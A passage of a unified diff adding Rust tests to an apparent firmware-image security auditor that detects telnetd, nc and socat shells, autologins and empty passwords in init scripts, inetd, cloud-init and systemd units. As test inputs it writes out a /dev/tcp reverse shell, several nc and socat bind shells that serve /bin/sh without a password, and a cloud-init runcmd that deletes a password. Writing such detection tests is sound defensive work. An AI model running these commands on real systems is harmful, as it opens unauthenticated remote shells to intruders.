@@ -382,6 +382,34 @@ fn a_directory_among_the_crontabs_is_looked_into_and_is_none_itself() {
     assert_eq!(says(&little, None, REMOTE), [format!("{table}: telnetd")]);
 }
 
+/// A command that ends a program, or asks whether it is there, starts none: who
+/// reads the crontabs is not running then.
+#[test]
+fn a_program_that_is_only_spoken_of_reads_nothing() {
+    let of = |command: &str| {
+        let little = good();
+        little
+            .tools()
+            .file("/usr/sbin/telnetd", 0o755, linked().bytes())
+            .file("/usr/sbin/crond", 0o755, linked().bytes())
+            .file("/etc/init.d/rcS", 0o755, format!("#!/bin/sh\n{command}\n"))
+            .file("/etc/crontab", 0o644, "@reboot root /usr/sbin/telnetd\n");
+        says(&little, None, REMOTE)
+    };
+    for command in [
+        "killall crond",
+        "[ -x /usr/sbin/crond ] || true",
+        "mkdir -p /run/crond",
+        "echo 'no crond'",
+        "start-stop-daemon --stop --exec /usr/sbin/crond",
+    ] {
+        assert_eq!(of(command), ["pass"], "{command}");
+    }
+    for command in ["crond", "start-stop-daemon --start --exec /usr/sbin/crond"] {
+        assert_eq!(of(command), ["/etc/crontab: telnetd"], "{command}");
+    }
+}
+
 /// `x.service` that starts this file.
 fn starting(path: &str, says: &[u8]) -> Little {
     let little = with_systemd();
@@ -676,6 +704,22 @@ fn who_gets_the_shell_is_told_by_the_command() {
             "bash -c 'bash -i >& /dev/tcp/10.0.0.1/23 0>&1'",
             "neither is on the disk",
         ),
+        // A whole command in one word, and what becomes a shell for root.
+        ("nc -l -p 23 -c '/bin/sh -l'", "needs no password"),
+        (
+            "nc -L -p 23 /bin/sh",
+            "whoever reaches it needs no password",
+        ),
+        (
+            "socat TCP-LISTEN:23,fork EXEC:'su - www',pty",
+            "needs no password",
+        ),
+        ("nc -lk -p 23 -e '/bin/login -f www'", "needs no password"),
+        ("nc -lk -p 23 -e /bin/login", "without encryption"),
+        (
+            "socat TCP6-LISTEN:23,fork SYSTEM:login",
+            "without encryption",
+        ),
     ] {
         assert!(of(line).contains(says), "{line}: {}", of(line));
     }
@@ -689,6 +733,9 @@ fn who_gets_the_shell_is_told_by_the_command() {
         "ttyd -i /run/ttyd.sock /bin/sh",
         "gotty -a 127.0.0.1 /bin/sh",
         "telnetd -F -b 127.0.0.1",
+        "nc -l -p 23 -c '/opt/own/handler -i'",
+        "socat TCP-LISTEN:23,fork EXEC:/opt/own/login-page",
+        "socat TCP-LISTEN:23,fork EXEC:'su www -c /opt/own/handler'",
     ] {
         assert_eq!(of(line), "", "{line}");
     }
@@ -699,6 +746,153 @@ fn who_gets_the_shell_is_told_by_the_command() {
         "{}",
         of(asks)
     );
+}
+
+/// What gets everything that comes over the network, and is no shell, is named:
+/// nobody looked at what it does.
+#[test]
+fn a_program_that_is_handed_the_network_is_told() {
+    let little = good();
+    little.file("/usr/bin/socat", 0o755, linked().bytes()).file(
+        "/etc/init.d/rcS",
+        0o755,
+        "#!/bin/sh\nsocat TCP-LISTEN:80,fork EXEC:'/opt/own/page -v' &\n",
+    );
+    let rules = little.look(None);
+    let rule = super::of(&rules, REMOTE);
+    let note = rule.note.as_deref().unwrap_or_default();
+    assert!(rule.findings.is_empty(), "{rule:?}");
+    assert!(
+        note.contains("1 command hands what comes over the network"),
+        "{note}"
+    );
+    assert!(
+        note.contains("/opt/own/page for socat in /etc/init.d/rcS"),
+        "{note}"
+    );
+}
+
+/// What is started in each branch is started each time, whatever it is told.
+#[test]
+fn what_each_branch_starts_hangs_on_none_of_them() {
+    let of = |script: &str| {
+        let little = good();
+        little
+            .file("/usr/sbin/telnetd", 0o755, linked().bytes())
+            .file("/etc/init.d/rcS", 0o755, format!("#!/bin/sh\n{script}\n"));
+        why(&little, REMOTE)
+    };
+    for script in [
+        "[ -e /run/a ] && telnetd -K || telnetd",
+        "if grep -q x /run/a; then telnetd -p 24; else telnetd; fi",
+        "case \"$(uname -n)\" in a*) telnetd ;; b*) telnetd -p 24 ;; *) telnetd -p 25 ;; esac",
+        "if [ -z \"$(cat /run/a)\" ]; then telnetd; else telnetd -p \"$(cat /run/a)\"; fi",
+    ] {
+        let why = of(script);
+        assert!(!why.contains("only"), "{script}: {why}");
+    }
+    for (script, only) in [
+        (
+            "[ -e /run/a ] && telnetd",
+            "only where `[ -e /run/a ]` succeeds.",
+        ),
+        (
+            "case \"$(uname -n)\" in a*) telnetd ;; b*) telnetd ;; esac",
+            "only where `$(uname -n)` is `a*`, or only where `$(uname -n)` is `b*`.",
+        ),
+        // What stands around both, and a branch before them that starts nothing.
+        (
+            "if [ -e /run/a ]; then if [ -e /run/b ]; then telnetd; else telnetd -K; fi; fi",
+            "only where `[ -e /run/a ]` succeeds.",
+        ),
+        (
+            "case \"$(uname -n)\" in a*) ;; b*) telnetd ;; *) telnetd -p 25 ;; esac",
+            "only where `$(uname -n)` is not `a*`.",
+        ),
+        (
+            "if [ -e /run/a ]; then :; elif [ -e /run/b ]; then telnetd; else telnetd -K; fi",
+            "only where `[ -e /run/a ]` fails.",
+        ),
+        // Nobody calls it.
+        (
+            "own() { if [ -e /run/b ]; then telnetd; else telnetd -K; fi; }",
+            "only by a function `own` of `/etc/init.d/rcS` that nothing is seen to call.",
+        ),
+    ] {
+        let why = of(script);
+        assert!(why.ends_with(only), "{script}: {why}");
+    }
+}
+
+/// What a link is and where it leads stands on the disk, and some devices the
+/// kernel makes itself.
+#[test]
+fn a_script_that_asks_about_links_and_devices_has_an_answer() {
+    let of = |script: &str| {
+        let little = good();
+        little
+            .tools()
+            .file("/usr/sbin/telnetd", 0o755, linked().bytes())
+            .file("/etc/real", 0o644, "x")
+            .link("/etc/own", "real")
+            .link("/var/run", "/run")
+            .file("/etc/init.d/rcS", 0o755, format!("#!/bin/sh\n{script}\n"));
+        match &says(&little, None, REMOTE)[..] {
+            [one] if one == "pass" => "never".to_string(),
+            _ => why(&little, REMOTE),
+        }
+    };
+    for script in [
+        "[ -L /etc/own ] && telnetd",
+        "[ -h /etc/own ] && [ ! -L /etc/real ] && telnetd",
+        "[ \"$(readlink /etc/own)\" = real ] && telnetd",
+        "cd /etc; [ \"$(readlink own)\" = real ] && telnetd",
+        "[ \"$(readlink -f /etc/own)\" = /etc/real ] && telnetd",
+        "if [ ! -c /dev/null ]; then exit 1; fi; telnetd",
+        "[ -L /var/run ] && telnetd",
+    ] {
+        let why = of(script);
+        assert!(why != "never" && !why.contains("only"), "{script}: {why}");
+    }
+    for script in [
+        "[ -L /etc/real ] && telnetd",
+        "[ -L /etc/none ] && telnetd",
+        "[ ! -L /var/run ] && [ -d /var/run ] && telnetd",
+        "[ -b /dev/null ] && telnetd",
+        "[ -n \"$(readlink /etc/real)\" ] && telnetd",
+    ] {
+        assert_eq!(of(script), "never", "{script}");
+    }
+    // What is in memory by then may be anything.
+    for script in ["[ -L /run/x ] && telnetd", "[ -L /dev/sound ] && telnetd"] {
+        assert!(of(script).contains("only where"), "{script}");
+    }
+}
+
+/// inetd is told which of the many a program is to be, whatever the program is
+/// called.
+#[test]
+fn a_program_that_is_many_in_one_has_several_names() {
+    let of = |server: &str| {
+        let little = good();
+        little
+            .file("/usr/sbin/inetd", 0o755, linked().bytes())
+            .file("/bin/toybox-x86_64", 0o755, linked().bytes())
+            .file("/bin/busybox.suid", 0o755, linked().bytes())
+            .file("/bin/other", 0o755, linked().bytes())
+            .file("/etc/init.d/rcS", 0o755, "#!/bin/sh\n/usr/sbin/inetd\n")
+            .file(
+                "/etc/inetd.conf",
+                0o644,
+                format!("telnet stream tcp nowait root {server} telnetd -i\n"),
+            );
+        says(&little, None, REMOTE)
+    };
+    for server in ["/bin/busybox", "/bin/busybox.suid", "/bin/toybox-x86_64"] {
+        assert_eq!(of(server), ["/etc/inetd.conf: telnetd"], "{server}");
+    }
+    // Another one is only told that it is called so.
+    assert_eq!(of("/bin/other"), ["pass"]);
 }
 
 /// Without a first program the kernel does what it can.
@@ -1317,6 +1511,95 @@ fn what_the_first_start_makes_is_said() {
         little.file(path, 0o644, "");
         assert!(said(&little).is_empty(), "{path}");
     }
+}
+
+/// `NoCloud` is told where its data is: by a path, or by the name of a file
+/// system. What cannot be found there leaves no answer.
+#[test]
+fn data_for_the_first_start_is_where_the_settings_say() {
+    const EMPTY: &str = "no-empty-password";
+    let system = |settings: &str| {
+        let little = with_systemd();
+        little
+            .file("/usr/bin/cloud-init", 0o755, linked().bytes())
+            .file(
+                "/usr/lib/systemd/system/x.service",
+                0o644,
+                "[Service]\nExecStart=/usr/bin/cloud-init init\n",
+            )
+            .link(
+                "/etc/systemd/system/multi-user.target.wants/x.service",
+                "/usr/lib/systemd/system/x.service",
+            )
+            .file(
+                "/etc/cloud/cloud.cfg",
+                0o644,
+                "users: [default]\nsystem_info: {default_user: {name: field}}\n",
+            )
+            .file("/etc/cloud/cloud.cfg.d/50-place.cfg", 0o644, settings);
+        little
+    };
+    let data = "#cloud-config\nchpasswd:\n  users:\n  - {name: field, password: x, type: text}\n\
+                runcmd:\n- passwd -d www\n- nc -l -p 23 -e /bin/sh\n";
+    let by_path = "datasource_list: [NoCloud, None]\n\
+                   datasource: {NoCloud: {seedfrom: file:///srv/first/}}\n";
+    let by_name = "datasource: {NoCloud: {fs_label: firmware}}\n";
+    let whole = |settings: &str, place: &str| {
+        let little = system(settings);
+        little
+            .file("/usr/bin/nc", 0o755, linked().bytes())
+            .file("/usr/bin/passwd", 0o755, linked().bytes())
+            .file(
+                "/etc/fstab",
+                0o644,
+                "LABEL=FIRMWARE /mnt/fat vfat defaults 0 2\n",
+            );
+        if !place.is_empty() {
+            little.file(&format!("{place}/user-data"), 0o644, data);
+        }
+        little
+    };
+    for (settings, place) in [(by_path, "/srv/first"), (by_name, "/mnt/fat")] {
+        let little = whole(settings, place);
+        assert_eq!(
+            says(&little, None, REMOTE),
+            [format!("{place}/user-data: nc")]
+        );
+        assert_eq!(
+            says(&little, None, EMPTY),
+            [format!("{place}/user-data: www")]
+        );
+        let limits = little.limits().join("\n");
+        let its = "Its password is on the disk as it is typed";
+        assert!(limits.contains(its), "{settings}: {limits}");
+        assert!(
+            !limits.contains("No password for it"),
+            "{settings}: {limits}"
+        );
+        // It is told where, and nothing is there.
+        let little = whole(settings, "");
+        assert_eq!(says(&little, None, REMOTE), ["not_answered"], "{settings}");
+        let note = why_not(&little, REMOTE);
+        assert!(note.contains("has cloud-init take its data from"), "{note}");
+        // It was here before, and asks nobody any more.
+        little.file("/etc/cloud/cloud-init.disabled", 0o644, "");
+        assert_eq!(says(&little, None, REMOTE), ["pass"], "{settings}");
+    }
+    // Without such a word nobody misses anything, and what comes from the
+    // network is on no disk.
+    for settings in [
+        "datasource_list: [NoCloud, None]\n",
+        "datasource: {NoCloud: {seedfrom: http://10.0.0.1/}}\n",
+    ] {
+        let little = whole(settings, "");
+        assert_eq!(says(&little, None, REMOTE), ["pass"], "{settings}");
+    }
+}
+
+/// Why a rule has no answer.
+fn why_not(little: &Little, id: &str) -> String {
+    let rules = little.look(None);
+    super::of(&rules, id).note.clone().unwrap_or_default()
 }
 
 /// A boot loader on a partition that the system never mounts tells the kernel
@@ -2570,6 +2853,13 @@ fn what_a_script_changes_by_a_list_is_not_taken_for_what_is_there() {
     for (script, called) in [
         ("#!/bin/sh\ngrep -v '^#' $2\n", called),
         ("#!/bin/sh\ngrep -v '^#' $2\necho x >> /etc/motd\n", called),
+        // What it reads in is a part of it, and a file with a format of its own
+        // says something else.
+        (
+            "#!/bin/sh\n. $2\nsed -i s/a/b/ $(find /srv -name x)\n",
+            called,
+        ),
+        (HARDENS, "/usr/sbin/harden -c /etc/inittab"),
         (HARDENS, "true"),
     ] {
         let little = system(script, called);
@@ -2612,4 +2902,687 @@ fn a_script_may_look_through_a_directory_for_each_of_many_names() {
             .any(|one| one.what == "/etc/init.d/rcS: /etc/passwd"),
         "{found:#?}"
     );
+}
+
+/// Why each server of the kind is started, for whoever starts `/usr/bin/own`.
+fn told_of(little: &Little) -> String {
+    let startup = crate::facts::startup::Startup::read(&little.tree);
+    let is_it = |one: &&crate::facts::startup::Started| {
+        let own = one.words.first();
+        own.is_some_and(|own| own.ends_with(b"telnetd"))
+    };
+    let only = |one: &crate::facts::startup::Started| {
+        one.only.as_deref().unwrap_or("each time").to_string()
+    };
+    let all: Vec<String> = startup.started.iter().filter(is_it).map(only).collect();
+    all.join("; ")
+}
+
+/// A service that runs `/usr/bin/own`, with a line of its own.
+pub(super) fn a_service_with(line: &str, body: &str) -> Little {
+    let little = with_systemd();
+    little.tools();
+    little
+        .file(
+            "/usr/lib/systemd/system/own.service",
+            0o644,
+            format!("[Service]\n{line}\nExecStart=/usr/bin/own\n"),
+        )
+        .link(
+            "/etc/systemd/system/multi-user.target.wants/own.service",
+            "/usr/lib/systemd/system/own.service",
+        )
+        .file("/usr/bin/own", 0o755, format!("#!/bin/sh\n{body}\n"))
+        .link("/usr/sbin/telnetd", "/bin/busybox");
+    little
+}
+
+/// A script often asks somebody what to do where it has a terminal, and does
+/// something else without one. What systemd, cron and udev start has none, as
+/// long as nobody gives it one: `systemd.exec(5)`, `StandardInput=`.
+#[test]
+fn what_a_menu_would_do_is_not_done_where_there_is_no_terminal() {
+    const DO: &str = "telnetd -l /bin/sh";
+    let asks = [
+        "[ -t 0 ]",
+        "[[ -t 0 ]]",
+        "test -t 0",
+        "tty -s",
+        "[ -t 0 -a -e /etc ]",
+        "[ ! -t 0 ] || true && [ -t 0 ]",
+        "[ -t 0 ] && [ -t 1 ]",
+        "is_asked() { [ -t 0 ]; }; is_asked",
+        "[ -t 0 ] && A=1 || A=0; [ $A = 1 ]",
+        "[[ $A == [01] ]] || { [[ -t 0 ]] && A=1 || A=0; }; [[ $A == 1 ]]",
+        "f() { [[ $A == [01] ]] || { [[ -t 0 ]] && A=1 || A=0; }; }; f; (( $A ))",
+        // Whoever would show a question cannot.
+        "whiptail --yesno 'Now?' 9 9",
+        "[ \"$(whiptail --menu x 9 9 a b 3>&1 1>&2 2>&3)\" = a ]",
+        "A=$(dialog --menu x 9 9 a b 3>&1 1>&2; echo $? > /tmp/x); [ \"$A\" ]",
+    ];
+    for asks in asks {
+        for (body, wanted) in [
+            (format!("if {asks}; then {DO}; fi"), ""),
+            (format!("if {asks}; then exit 0; fi\n{DO}"), "each time"),
+        ] {
+            let little = a_service_with("", &body);
+            assert_eq!(told_of(&little), wanted, "{body}");
+        }
+    }
+    let menu = format!("[ -t 0 ] && {DO}");
+    let says = format!("[ -t 1 ] && {DO}");
+    let perhaps = |number: u8| format!("only where `[ -t {number} ]` succeeds");
+    for (line, body, wanted) in [
+        ("StandardInput=tty", &menu, perhaps(0)),
+        (
+            "StandardInput=tty-force\nTTYPath=/dev/tty2",
+            &menu,
+            perhaps(0),
+        ),
+        ("StandardInput=null", &menu, String::new()),
+        (
+            "StandardInput=tty",
+            &format!("whiptail --yesno x 9 9 && {DO}"),
+            "only where `whiptail --yesno x 9 9` succeeds".to_string(),
+        ),
+        // What it puts out is seen there, and nobody can answer.
+        ("StandardOutput=tty", &menu, String::new()),
+        ("StandardOutput=journal+console", &menu, String::new()),
+        ("StandardOutput=tty", &says, perhaps(1)),
+        ("StandardInput=tty", &says, perhaps(1)),
+        ("StandardOutput=journal", &says, String::new()),
+        // The number is not one that anybody can answer for.
+        ("", &format!("[ -t 7 ] && {DO}"), perhaps(7)),
+        // It takes one by itself.
+        ("", &format!("exec < /dev/tty1\n{menu}"), perhaps(0)),
+        (
+            "",
+            &format!("exec 0<> /dev/console 1>&0\n{menu}"),
+            perhaps(0),
+        ),
+        ("", &format!("exec < /etc/hostname\n{menu}"), String::new()),
+    ] {
+        let little = a_service_with(line, body);
+        assert_eq!(told_of(&little), wanted, "{line}: {body}");
+    }
+    // Whoever is started by a start script, or logs in, has one perhaps.
+    let started = |path: &str, text: &str| {
+        let little = with_systemd();
+        little.tools();
+        little
+            .file(path, 0o755, text)
+            .file("/usr/bin/own", 0o755, format!("#!/bin/sh\n{menu}\n"))
+            .link("/usr/sbin/crond", "/bin/busybox")
+            .link("/usr/bin/crontab", "/bin/busybox")
+            .file("/usr/lib/systemd/systemd-udevd", 0o755, linked().bytes())
+            .link("/usr/sbin/telnetd", "/bin/busybox")
+            .link("/sbin/agetty", "/bin/busybox");
+        for (unit, starts) in [
+            ("cron.service", "/usr/sbin/crond -f"),
+            ("tty.service", "-/sbin/agetty --autologin root tty1"),
+        ] {
+            let path = format!("/usr/lib/systemd/system/{unit}");
+            let wants = format!("/etc/systemd/system/multi-user.target.wants/{unit}");
+            little.link(&wants, &path).file(
+                &path,
+                0o644,
+                format!("[Service]\nExecStart={starts}\n"),
+            );
+        }
+        told_of(&little)
+    };
+    assert_eq!(started("/etc/profile", "/usr/bin/own\n"), perhaps(0));
+    assert_eq!(started("/etc/crontab", "* * * * * root /usr/bin/own\n"), "");
+    assert_eq!(
+        started("/etc/udev/rules.d/9-own.rules", "RUN+=\"/usr/bin/own\"\n"),
+        ""
+    );
+    // The same words of the same script, once with and once without.
+    let little = a_service_with("", &menu);
+    little
+        .file(
+            "/usr/lib/systemd/system/other.service",
+            0o644,
+            "[Service]\nStandardInput=tty\nExecStart=/usr/bin/own\n",
+        )
+        .link(
+            "/etc/systemd/system/multi-user.target.wants/other.service",
+            "/usr/lib/systemd/system/other.service",
+        );
+    assert_eq!(told_of(&little), perhaps(0));
+}
+
+/// `getopts` goes through the words that a script is given: where these are
+/// known, so is what it does for them.
+#[test]
+fn a_script_does_what_the_options_say_that_it_is_given() {
+    const SAVES: &str = "count=7\nuser=\nwhile getopts u:c:qt opt; do\n case $opt in\n \
+        u) user=$OPTARG;;\n c) count=$OPTARG;;\n q) quiet=1;;\n t) telnetd -l /bin/sh;;\n \
+        *) exit 1;;\n esac\ndone\nshift $((OPTIND - 1))\n\
+        [ -z \"$user\" ] || busybox telnetd -l \"$user\"\n[ \"$1\" = last ] && telnetd -l $count\n";
+    let words = |given: &str| {
+        let little = a_service_with("", &format!("/usr/bin/saves {given}"));
+        little.file("/usr/bin/saves", 0o755, format!("#!/bin/sh\n{SAVES}"));
+        let startup = crate::facts::startup::Startup::read(&little.tree);
+        let is_it = |one: &&crate::facts::startup::Started| one.words.contains(&b"-l".to_vec());
+        let told = |one: &crate::facts::startup::Started| {
+            let last = one.words.last().cloned().unwrap_or_default();
+            let last = String::from_utf8(last).unwrap();
+            let only = one.only.as_deref().map(|only| format!(" ({only})"));
+            format!("{last}{}", only.unwrap_or_default())
+        };
+        let all: Vec<String> = startup.started.iter().filter(is_it).map(told).collect();
+        all.join("; ")
+    };
+    for (given, wanted) in [
+        ("last", "7"),
+        ("-c 5 last", "5"),
+        ("-c5 last", "5"),
+        ("-q -c 5 -- last", "5"),
+        ("-qc 5 last", "5"),
+        ("-c 5 other", ""),
+        ("-t other", "/bin/sh"),
+        ("-qt last", "/bin/sh; 7"),
+        ("-u root last", "root; 7"),
+        ("-x last", ""),
+        // Only a word in front is an option.
+        ("last -t", "7"),
+    ] {
+        assert_eq!(words(given), wanted, "{given}");
+    }
+    // Nobody knows what is in the first one.
+    let found = words("$(cat /run/x) last");
+    assert!(found.contains("/bin/sh (only where"), "{found}");
+}
+
+/// What a script has in a variable another one that it starts gets only where
+/// somebody exports it: `environ(7)`.
+#[test]
+fn another_script_gets_only_what_is_exported() {
+    let told = |line: &str, body: &str| {
+        let little = a_service_with(line, body);
+        little.file(
+            "/usr/bin/child",
+            0o755,
+            "#!/bin/sh\n[ \"$X\" = 1 ] && telnetd -l /bin/sh\n",
+        );
+        told_of(&little)
+    };
+    for body in [
+        "export X=1\nchild",
+        "X=1\nexport X\nchild",
+        "export X\nX=1\nchild",
+        "X=1 child",
+        "env X=1 child",
+        "X=0\nX=1 child",
+        "set -a\nX=1\nset +a\nchild",
+        "set -e -o allexport\nX=1\nchild",
+        "declare -x X=1\nchild",
+        "f() { export X=1; }\nf\nchild",
+        "exec env X=1 /usr/bin/child",
+        "sh -c 'X=1 child'",
+    ] {
+        assert_eq!(told("", body), "each time", "{body}");
+    }
+    assert_eq!(told("Environment=X=1", "child"), "each time");
+    for body in [
+        "X=1\nchild",
+        "X=1\neval \"$(apt-config shell Y Dir::Cache/d)\"\nchild",
+        "X=1\neval \"echo '$(cat /run/x)' > /etc/hostname\"\nchild",
+        "X=1\neval \"Y=$(cat /run/x)\"\nchild",
+        // There is no such file, whichever it is.
+        "X=1\n. $HOME/.settings\nchild",
+        "X=1\n. ~/.settings\nchild",
+        "X=1\n. /etc/own/$(cat /run/x)/settings\nchild",
+        "X=1\nexport Y\nchild",
+        "set -e\nX=1\nchild",
+        "declare -i X=1\nchild",
+        "f() { local X=1; child; }\nf",
+        "export X=1\nX=0 child",
+        "X=1 other\nchild",
+    ] {
+        assert_eq!(told("", body), "", "{body}");
+    }
+    for body in [
+        "[ -e /run/x ] && export X\nX=1\nchild",
+        "X=1\nexport $(cat /run/names)\nchild",
+        "eval \"$(cat /run/settings)\"\nX=1\nchild",
+        "eval \"$(cat /run/x) y\"\nX=1\nchild",
+        ". /etc/$(cat /run/x)\nX=1\nchild",
+        ". /run/$(cat /run/x)/settings\nX=1\nchild",
+        ". /usr/$(cat /run/x)/child\nX=1\nchild",
+        "eval \"export $(cat /run/x)=y\"\nX=1\nchild",
+        "export X=1\neval $(apt-config shell Y Dir::Cache/d X Dir::State/d)\nchild",
+        ". /run/settings\nX=1\nchild",
+        "X=$(cat /run/x) child",
+    ] {
+        let only = "only where `[ \"$X\" = 1 ]` succeeds";
+        assert_eq!(told("", body), only, "{body}");
+    }
+}
+
+/// A script that only a function starts which nobody is seen to call is read, and
+/// what that one starts is named: menus call each other for ever.
+#[test]
+fn a_script_that_two_functions_away_starts_is_named_and_not_read() {
+    let system = |body: &str| {
+        let little = a_service_with("", body);
+        little
+            .file("/usr/bin/near", 0o755, "#!/bin/sh\nfar\n")
+            .file("/usr/bin/far", 0o755, "#!/bin/sh\ntelnetd -l /bin/sh\n");
+        little
+    };
+    let little = system("menu() { near; }\ntrue");
+    assert_eq!(told_of(&little), "");
+    let rules = little.look(None);
+    let note = of(&rules, REMOTE).note.clone().unwrap_or_default();
+    assert!(
+        note.contains("1 script was not read") && note.contains("`/usr/bin/far`"),
+        "{note}"
+    );
+    let little = system("menu() { far; }\ntrue");
+    let only = "nothing is seen to call the function `menu` that it stands in";
+    assert_eq!(told_of(&little), only);
+    // It is started otherwise, too.
+    let little = system("menu() { near; }\n[ -e /run/x ] && near");
+    assert_eq!(told_of(&little), "only where `[ -e /run/x ]` succeeds");
+    let rules = little.look(None);
+    let note = of(&rules, REMOTE).note.clone().unwrap_or_default();
+    assert!(!note.contains("/usr/bin/far"), "{note}");
+}
+
+/// A file that one script writes when the system starts and another one reads in:
+/// it changes the variables that are set in it, and no others.
+#[test]
+fn what_is_read_in_changes_only_what_it_sets() {
+    let told = |writes: &str| {
+        let body = "X=1\n. /run/own/env\n[ $X = 1 ] || telnetd -l /bin/sh";
+        let little = a_service_with("ExecStartPre=/usr/bin/writes", body);
+        little.file("/usr/bin/writes", 0o755, format!("#!/bin/sh\n{writes}\n"));
+        told_of(&little)
+    };
+    for writes in [
+        "echo \"MODEL=$(uname -r)\" > /run/own/env",
+        "printf 'A=b\\nC=d\\n' > /run/own/env",
+        "cat > /run/own/env <<E\n# Of this machine\nexport MODEL='$1 x'\nNAME=$2\nE",
+        "echo A=1 > /run/own/env\n[ -e /run/x ] && echo \"B=$1\" >> /run/own/env",
+        "case $1 in a) echo A=1 > /run/own/env;; *) echo B=1 > /run/own/env;; esac",
+    ] {
+        assert_eq!(told(writes), "", "{writes}");
+    }
+    for writes in [
+        "",
+        "own-tool > /run/own/env",
+        "echo \"X=$1\" > /run/own/env",
+        "echo A=1 > /run/own/env\n[ -e /run/x ] && echo \"X=$1\" >> /run/own/env",
+        "echo \"$(cat /run/y)\" > /run/own/env",
+        "echo \"$(cat /run/y)=1\" > /run/own/env",
+        "echo 'A=1; own-tool' > /run/own/env",
+        "cp /mnt/env /run/own/env",
+    ] {
+        let only = "only where `[ $X = 1 ]` fails";
+        assert_eq!(told(writes), only, "{writes}");
+    }
+}
+
+/// A script logs somebody in, and who that is only the running system knows: it
+/// is one of the accounts, and not the next word.
+#[test]
+fn whoever_is_logged_in_by_a_script_is_an_account() {
+    for line in [
+        "exec agetty -a $(cat /run/who) -J tty1",
+        "exec /sbin/agetty --autologin \"$(cat /run/who)\" --noclear tty1",
+        "login -f $(cat /run/who) TERM=linux",
+    ] {
+        let little = a_service_with("StandardInput=tty", line);
+        little
+            .link("/sbin/agetty", "/bin/busybox")
+            .link("/bin/login", "/bin/busybox")
+            .file(
+                "/etc/passwd",
+                0o644,
+                "root:x:0:0:root:/root:/bin/sh\ndev:x:1000:1000::/home/dev:/bin/sh\n",
+            )
+            .file("/home/dev/.profile", 0o644, "telnetd -l /bin/sh\n");
+        assert_eq!(told_of(&little), "each time", "{line}");
+        let rules = little.look(None);
+        let note = of(&rules, REMOTE).note.clone().unwrap_or_default();
+        assert!(!note.contains("is no account"), "{line}: {note}");
+    }
+}
+
+/// Which unit a script starts can be a word that nobody knows here. That is said
+/// where systemd is there to hear it.
+#[test]
+fn a_unit_without_a_name_is_told_where_there_is_somebody_who_starts_it() {
+    const DO: &str = "systemctl start $(cat /run/one)\nsystemctl start x@$(cat /run/one).service";
+    let little = a_service_with("", DO);
+    let limits = note(&little);
+    for says in [
+        "`/usr/bin/own` starts a unit, and nothing here says which one that is",
+        "`/usr/bin/own` starts the unit `x@$().service`, and nothing here says which one that is",
+    ] {
+        assert!(limits.contains(says), "{limits}");
+    }
+    let little = good();
+    little.tools();
+    little
+        .file("/etc/init.d/rcS", 0o755, "#!/bin/sh\n/usr/bin/own\n")
+        .file("/usr/bin/own", 0o755, format!("#!/bin/sh\n{DO}\n"));
+    let limits = note(&little);
+    assert!(!limits.contains("nothing here says which"), "{limits}");
+}
+
+/// A script often changes a setting of a display manager by which nothing is
+/// started, with a word that nobody knows here: what the file starts is as before.
+/// One that it does start is read.
+#[test]
+fn a_changed_setting_that_starts_nothing_is_no_open_question() {
+    const CONFIG: &str = "/etc/lightdm/lightdm.conf";
+    let with = |script: &str| {
+        let little = a_service_with("", script);
+        little
+            .file("/usr/sbin/lightdm", 0o755, linked().bytes())
+            .file(
+                CONFIG,
+                0o644,
+                "[Seat:*]\n#autologin-user=\ngreeter-setup-script=/usr/bin/one\n",
+            )
+            .file("/usr/bin/one", 0o755, "#!/bin/sh\ntrue\n")
+            .file("/usr/bin/two", 0o755, "#!/bin/sh\ntelnetd -l /bin/sh\n");
+        (told_of(&little), little.limits().join("\n"))
+    };
+    let start = "/usr/sbin/lightdm &\n";
+    let user = "s/^\\(#\\|\\)autologin-user=.*/autologin-user=$(cat /run/user)/";
+    // Beside another file that is written and starts something.
+    let more = "echo '@reboot root /usr/bin/one' > /etc/cron.d/x";
+    let (told, limits) = with(&format!("{start}sed {CONFIG} -i -e \"{user}\"\n{more}"));
+    assert_eq!(told, "");
+    assert!(!limits.contains("was not read"), "{limits}");
+    let (told, limits) = with(&format!(
+        "{start}sed -i 's,/usr/bin/one,/usr/bin/two,' {CONFIG}"
+    ));
+    assert_eq!(told, "each time", "{limits}");
+}
+
+/// Nobody has an empty password where a console logs somebody in by itself, and
+/// nobody is asked for one there either: the answer about empty ones says so.
+#[test]
+fn whoever_is_logged_in_by_itself_is_named_beside_the_empty_passwords() {
+    let of_a_unit = |line: &str| {
+        let little = with_systemd();
+        little
+            .file("/sbin/agetty", 0o755, linked().bytes())
+            .file(
+                "/usr/lib/systemd/system/tty.service",
+                0o644,
+                format!("[Service]\nExecStart={line}\n"),
+            )
+            .link(
+                "/etc/systemd/system/multi-user.target.wants/tty.service",
+                "/usr/lib/systemd/system/tty.service",
+            );
+        let rules = little.look(None);
+        let rule = of(&rules, "no-empty-password");
+        assert_eq!(rule.outcome, Outcome::Pass, "{rule:?}");
+        rule.note.clone().unwrap_or_default()
+    };
+    const ENDS: &str = "nobody is asked for a password there, and that is no empty one.";
+    let note = of_a_unit("-/sbin/agetty --autologin root --noclear tty1 linux");
+    let says = format!("`/usr/lib/systemd/system/tty.service` logs `root` in by itself: {ENDS}");
+    assert!(note.contains(&says), "{note}");
+    let note = of_a_unit("-/sbin/agetty --noclear tty1 linux");
+    assert!(!note.contains(ENDS), "{note}");
+    let little = good();
+    little.file(
+        "/etc/inittab",
+        0o644,
+        "::sysinit:/etc/init.d/rcS\ntty1::askfirst:-/bin/sh\n",
+    );
+    let rules = little.look(None);
+    let note = of(&rules, "no-empty-password")
+        .note
+        .clone()
+        .unwrap_or_default();
+    let says = format!("`/etc/inittab` logs `root` in by itself: {ENDS}");
+    assert!(note.contains(&says), "{note}");
+}
+
+/// What a sum comes to is known where it is the same for each value that a
+/// variable may have, and so is what an extended pattern fits.
+#[test]
+fn a_sum_and_a_pattern_are_answered_as_far_as_they_are_known() {
+    const DO: &str = "telnetd -l /bin/sh";
+    let told = |body: &str| told_of(&a_service_with("", &body.replace("DO", DO)));
+    let maybe = "[ -e /run/x ] && a=1 || a=0\n";
+    for (question, wanted) in [
+        ("(( $a == -1 )) && DO", ""),
+        ("(( a >= 0 )) && DO", "each time"),
+        ("if (( a > 1 )); then DO; else true; fi", ""),
+        ("(( a == 1 )) && DO", "only where `(( a == 1 ))` succeeds"),
+        ("(( a++ > 1 )) && DO", "only where `(( a++ > 1 ))` succeeds"),
+        (
+            "(( $(cat /run/y) == 1 )) && DO",
+            "only where `(( $(cat /run/y) == 1 ))` succeeds",
+        ),
+    ] {
+        assert_eq!(told(&format!("{maybe}{question}")), wanted, "{question}");
+    }
+    for (question, wanted) in [
+        ("[[ -1 =~ ^-?1$ ]] && DO", "each time"),
